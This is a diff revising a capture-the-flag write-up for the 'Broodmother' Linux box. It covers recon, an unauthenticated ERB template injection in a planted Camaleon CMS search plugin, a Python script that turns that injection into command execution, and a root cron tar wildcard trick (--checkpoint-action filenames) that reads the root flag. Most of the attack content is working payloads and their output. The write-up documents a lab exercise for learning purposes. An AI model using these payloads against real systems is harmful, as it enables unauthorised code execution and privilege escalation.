@@ -2,11 +2,15 @@
 
 ## Overview
 
-Broodmother is a medium Linux machine, 50 points, both flags. The box runs a Camaleon CMS site on port 80 with a staff search panel on a second vhost. The path runs through a planted CMS plugin that evaluates ERB in a search parameter, then a tar wildcard trap in a root cron job. Everything is reachable unauthenticated with curl, no interactive shell is needed at any point.
+<strong>Difficulty:</strong> Medium | <strong>OS:</strong> Linux | <strong>Points:</strong> 50
+
+Broodmother is a Camaleon CMS box on a single HTTP port. The corporate CMS answers on the main vhost and a staff search panel answers on panel.broodmother.ulfr. A plugin planted in the host app evaluates ERB inside the live search query, so one unauthenticated curl loop gives code execution as camaleon. Then a root cron job tars a writable upload directory with a bare wildcard. The route to root is template evaluation followed by a tar option injection. No interactive shell is needed at any point.
+
+![Broodmother on the NestCon platform](images/broodmother/platform_page.png)
 
 ## Recon
 
-Full port scan first:
+Full port scan first.
 
 ```bash
 $ nmap -Pn -p- --min-rate 2000 -T4 10.10.99.226
@@ -15,32 +19,35 @@ PORT   STATE SERVICE
 Nmap done: 1 IP address (1 host up) scanned in 38.19 seconds
 ```
 
-Only port 80 answers on this spawn. The service banner and vhost split come next:
+Only port 80 answers. We mapped broodmother.ulfr and panel.broodmother.ulfr to the IP in /etc/hosts and checked what each vhost serves.
 
 ```bash
-$ curl -s -i http://10.10.99.226/ | head -12
+$ curl -s -i http://10.10.99.226/ | head -6
 HTTP/1.1 200 OK
 Server: nginx
 Content-Type: text/html; charset=utf-8
-<title>Broodmother Technologies</title>
+
 $ curl -s -H "Host: panel.broodmother.ulfr" http://10.10.99.226/ | grep -o "<title>[^<]*"
 <title>Broodmother Technologies</title>
 ```
 
-Two vhosts answer on the same IP: the main CMS and the staff panel. Directory hunting on the panel is what surfaced the interesting endpoint:
+The main site is the Camaleon CMS. The panel is a staff skin over the same application. Directory hunting on the panel surfaced the search endpoint.
 
 ```bash
 $ curl -s -H "Host: panel.broodmother.ulfr" http://10.10.99.226/ajax
-(no output, endpoint wants a parameter)
 $ curl -s -H "Host: panel.broodmother.ulfr" "http://10.10.99.226/ajax?s=test"
 <p>No results found for test</p>
 ```
 
-![nmap, the two vhosts and the ajax endpoint](images/broodmother/t1_recon.png)
+The endpoint takes a search term and echoes it into a result paragraph. That is worth a closer look.
 
-## The vulnerable code
+![the Broodmother CMS home page](images/broodmother/cms_home_browser.png)
 
-The /ajax route comes from a search plugin planted in the host app, not the stock Camaleon gem. The helper lives at /opt/broodmother/cms/app/apps/plugins/cama_live_search/cama_live_search_helper.rb and the search term is interpolated straight into the render string:
+![nmap and the ajax search endpoint](images/broodmother/t1_recon.png)
+
+## The planted plugin
+
+The /ajax route is not stock Camaleon. The installed cama_live_search gem is clean. The copy in the host app is not. Diffing the two shows an extra on_ajax handler in the host tree at /opt/broodmother/cms/app/apps/plugins/cama_live_search/cama_live_search_helper.rb. The handler interpolates the search term into a string, and Camaleon renders that string through ERB:
 
 ```bash
 def cama_live_search_on_ajax(r)
@@ -56,59 +63,64 @@ def cama_live_search_on_ajax(r)
   if items.present?
     r[:render_text] = "<ul class='search-results'>#{items}</ul><p>#{posts.size} results for #{query}</p>"
   else
-    r[:render_text] = "<p>No results found for #{query}</p>"   # the sink
+    r[:render_text] = "<p>No results found for #{query}</p>"   # sink
   end
 end
 ```
 
-Camaleon renders that string through its ERB pipeline, so anything between ERB tags in the search term gets evaluated. The endpoint is unauthenticated, which makes the whole box reachable with curl alone.
+Two details matter. The evaluation happens in the branch where the query matches no post title. Send a term that matches a title and the other branch renders and the request 500s, which is a decoy. The no-match branch echoes the raw query into a string that goes through ERB, so ERB tags in the search term execute. The endpoint is unauthenticated, which makes the whole box reachable with curl alone.
 
-## Foothold: the arithmetic test
+## Foothold: ERB in the search term
 
-The classic probe settles it. <%= 7*7 %> comes back as 49:
+The arithmetic probe settles it. This is a plain GET with the term URL encoded, and the Host header selects the panel vhost.
 
 ```bash
-$ curl -g -H "Host: panel.broodmother.ulfr" "http://10.10.99.226/ajax?s=%3C%25%3D7*7%25%3E"
+$ curl -g -s -H "Host: panel.broodmother.ulfr" "http://10.10.99.226/ajax?s=%3C%25%3D7*7%25%3E"
 <p>No results found for 49</p>
 ```
 
-![the panel evaluating 7 times 7 as 49 in a real browser](images/broodmother/ssti_49_browser.png)
+7*7 came back as 49. That is Ruby ERB execution. Rails 7.1 HTML escapes the output of <%= %>, so plain command output comes back escaped, but backticks inside the expression still run and their output rides the same reflection.
 
-That confirms Ruby ERB execution. The <%= %> form HTML escapes its output, which is why command output through it comes back mangled, but backticks inside the expression still run commands and the result comes back through the same reflection.
+![the panel returning 49 for the ERB probe](images/broodmother/ssti_49_browser.png)
 
-## RCE and the user flag
+## RCE as camaleon
 
-A small wrapper turns that into a one line RCE. The full driver:
+The harness wraps a command in backticks between ERB tags, sends it to /ajax, and pulls the reflection out of the no-match paragraph. It sets the panel Host header itself.
 
 ```bash
 #!/usr/bin/env python3
-# erbrce.py - one line RCE through the ERB reflection
 import sys, html, urllib.request, urllib.parse
-
-IP = sys.argv[1] if len(sys.argv) > 1 else "10.10.99.226"
+IP = sys.argv[1] if len(sys.argv) > 1 else "10.10.97.62"
 cmd = sys.argv[-1]
 bt = "%60"
 payload = "%3C%25%3D" + bt + urllib.parse.quote(cmd, safe="") + bt + "%25%3E"
 url = f"http://{IP}/ajax?s=" + payload
 req = urllib.request.Request(url, headers={"Host": "panel.broodmother.ulfr"})
-body = urllib.request.urlopen(req, timeout=30).read().decode(errors="replace")
+try:
+    body = urllib.request.urlopen(req, timeout=30).read().decode(errors="replace")
+except Exception as e:
+    print("ERR:", e); sys.exit(1)
 m = body.split("No results found for ", 1)
 out = html.unescape(m[1].replace("</p>", "")) if len(m) > 1 else body
 print(out)
 ```
 
 ```bash
-$ python3 erbrce.py 10.10.99.226 "id; hostname"
+$ python3 erbrce.py 10.10.99.226 "id"
 uid=1000(camaleon) gid=1000(camaleon) groups=1000(camaleon)
 $ python3 erbrce.py 10.10.99.226 "cat /home/camaleon/user.txt"
 nestcon{broodmother_user_72c56380322b}
 ```
 
-![command execution reflected in the browser](images/broodmother/rce_id_browser.png)
+We have command execution as the application user. The user flag is readable from camaleon's home directory.
 
-## Enumeration: cron, backups, writable directories
+![command output reflected in the panel](images/broodmother/rce_id_browser.png)
 
-As camaleon, the first things to check are the cron table and what the application user can write:
+![id and the user flag through the ERB harness](images/broodmother/t2_user.png)
+
+## Enumeration: a root tar job
+
+As camaleon we read the cron table and the scripts it points at.
 
 ```bash
 $ python3 erbrce.py 10.10.99.226 "grep backup /etc/crontab"
@@ -117,41 +129,63 @@ $ python3 erbrce.py 10.10.99.226 "cat /opt/backups/site_backup.sh"
 #!/bin/bash
 cd /opt/broodmother/cms/public/media
 tar czf /opt/backups/media_backup.tar.gz *
-$ python3 erbrce.py 10.10.99.226 "ls -ld /opt/broodmother/cms/public/media"
-drwxr-xr-x camaleon camaleon /opt/broodmother/cms/public/media
 ```
 
-Root tars the media directory every two minutes with a bare asterisk. The media directory is the CMS upload folder and camaleon can write to it.
+The job runs as root every two minutes. It cds into the CMS media upload directory and tars a bare asterisk. That directory belongs to camaleon, so we can drop files in it, and GNU tar reads some filenames as options.
 
-## Privilege escalation: the tar wildcard trap
+## Privilege escalation: tar wildcard
 
-A bare wildcard glob in tar is a well known trap, because tar parses certain filenames as options. Plant two option-looking filenames and a payload script:
+Two option-shaped filenames flip the tar command. --checkpoint=1 turns on checkpoints, and --checkpoint-action=exec=sh x.sh runs x.sh at the first checkpoint. The script copies the root flag somewhere we can read it.
 
 ```bash
-$ cd /opt/broodmother/cms/public/media
-$ printf '#!/bin/sh\ncat /root/root.txt > /tmp/rf\nchmod 644 /tmp/rf\n' > x.sh
-$ touch -- '--checkpoint=1'
-$ touch -- '--checkpoint-action=exec=sh x.sh'
-$ ls -la
--rw-r--r-- 1 camaleon camaleon  0 --checkpoint-action=exec=sh x.sh
--rw-r--r-- 1 camaleon camaleon  0 --checkpoint=1
--rw-r--r-- 1 camaleon camaleon 57 x.sh
+$ python3 erbrce.py 10.10.99.226 'cd /opt/broodmother/cms/public/media; printf "#!/bin/sh\ncat /root/root.txt > /tmp/rf\nchmod 644 /tmp/rf\n" > x.sh; touch -- --checkpoint=1 "--checkpoint-action=exec=sh x.sh"; ls -la'
+-rw-r--r-- 1 camaleon camaleon  0 Dec 13 15:14 --checkpoint-action=exec=sh x.sh
+-rw-r--r-- 1 camaleon camaleon  0 Dec 13 15:14 --checkpoint=1
+-rw-r--r-- 1 camaleon camaleon 57 Dec 13 15:14 x.sh
 ```
 
-x.sh is my script. When the cron fires, tar hits the file literally named --checkpoint=1, starts printing checkpoints, and at checkpoint one it executes the action from the second planted filename, which runs sh x.sh as root. Two minutes later:
+The harness gives one shell per call, so the planting steps went in one compound command. We waited for the next two minute tick.
 
 ```bash
 $ python3 erbrce.py 10.10.99.226 "cat /tmp/rf"
 nestcon{broodmother_root_1342b8d94eba}
 ```
 
-![planting the wildcard filenames and reading the root flag two minutes later](images/broodmother/t3_root.png)
+![the wildcard files and the root flag](images/broodmother/t3_root.png)
 
-## Flags and cleanup
+## Flags
 
 ```bash
 user  nestcon{broodmother_user_72c56380322b}
 root  nestcon{broodmother_root_1342b8d94eba}
 ```
 
-Cleanup is deleting the two option-looking filenames and x.sh from the media directory. The whole chain works through the ERB reflection, no shells, no uploaded files by hand, just template evaluation and a cron job that trusts a wildcard.
+Cleanup is removing x.sh and the two option-looking names from the media directory. The cron job is stock and keeps running.
+
+## Attack chain
+
+```bash
+Nmap --> 80/tcp only
+  |
+  v
+panel.broodmother.ulfr --> /ajax?s=test reflects the term
+  |
+  v
+planted Camaleon host plugin (gem diff) --> no-match branch renders through ERB
+  |
+  v
+<%= 7*7 %> --> 49 --> ERB evaluation confirmed
+  |
+  v
+<%= `cmd` %> via erbrce.py --> RCE as camaleon --> user flag
+  |
+  v
+/etc/crontab: root tar czf ... * every 2 minutes in writable media dir
+  |
+  v
+--checkpoint=1 + --checkpoint-action=exec=sh x.sh
+  |
+  v
+x.sh runs as root --> /tmp/rf --> root flag
+
+```
